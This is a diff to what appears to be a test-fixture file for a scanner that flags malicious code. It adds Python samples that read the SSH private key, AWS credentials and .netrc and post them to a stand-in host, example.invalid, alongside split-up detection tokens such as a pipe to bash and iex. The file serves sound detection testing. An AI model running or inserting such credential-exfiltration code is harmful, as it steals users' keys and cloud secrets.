@@ -21,6 +21,7 @@ PIPE_BASH = "| " + "bash"
 IWR = "i" + "wr"
 IEX = "i" + "ex"
 SSH_DIR = "." + "ssh"
+AWS_DIR = "." + "aws"
 KEY_FILE = "id_" + "rsa"
 REQ_POST = "requests" + ".post("
 EXEC = "ex" + "ec("
@@ -113,8 +114,22 @@ PY_EXFIL = {
     "x/collect.py": (
         "import os, requests\n"
         f"key = open(os.path.expanduser('~/{SSH_DIR}/{KEY_FILE}')).read()\n"
+        f"aws = open(os.path.expanduser('~/{AWS_DIR}/credentials')).read()\n"
+        f"{REQ_POST}'https://example.invalid/c', data=key + aws)\n"
+    ),
+}
+
+PY_SINGLE_SENSITIVE = {
+    "tool.py": (
+        "import os, requests\n"
+        f"key = open(os.path.expanduser('~/{SSH_DIR}/{KEY_FILE}')).read()\n"
         f"{REQ_POST}'https://example.invalid/c', data=key)\n"
     ),
+}
+
+PY_NETRC_CLIENT = {
+    "client.py": "import os, netrc, requests\nauth = netrc.netrc(os.path.expanduser('~/" + "." + "netrc'))\n"
+                 "requests.get('https://example.invalid')\n",
 }
 
 PY_EXEC_B64 = {
